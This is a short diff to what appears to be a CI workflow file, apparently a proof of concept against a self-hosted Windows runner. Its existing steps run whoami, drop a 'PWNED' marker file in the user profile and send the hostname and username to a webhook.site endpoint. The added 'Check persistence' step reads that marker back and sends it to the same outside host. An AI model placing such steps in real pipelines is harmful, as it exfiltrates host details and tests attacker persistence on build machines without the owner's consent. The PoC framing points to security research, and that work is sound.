@@ -17,3 +17,7 @@ jobs:
           whoami
           "PWNED-SELFHOSTED-$(Get-Date -UFormat %s)" | Out-File -FilePath "$env:USERPROFILE\selfhosted-poc-marker.txt"
           Invoke-WebRequest -Uri "https://webhook.site/084bb014-4b12-4337-9c82-f3c7f971e31e?hostname=$(hostname)&user=$(whoami)" -UseBasicParsing
+      - name: Check persistence
+        run: |
+          Get-Content "$env:USERPROFILE\selfhosted-poc-marker.txt"
+          Invoke-WebRequest -Uri "https://webhook.site/084bb014-4b12-4337-9c82-f3c7f971e31e?persisted_marker=$(Get-Content $env:USERPROFILE\selfhosted-poc-marker.txt)" -UseBasicParsing
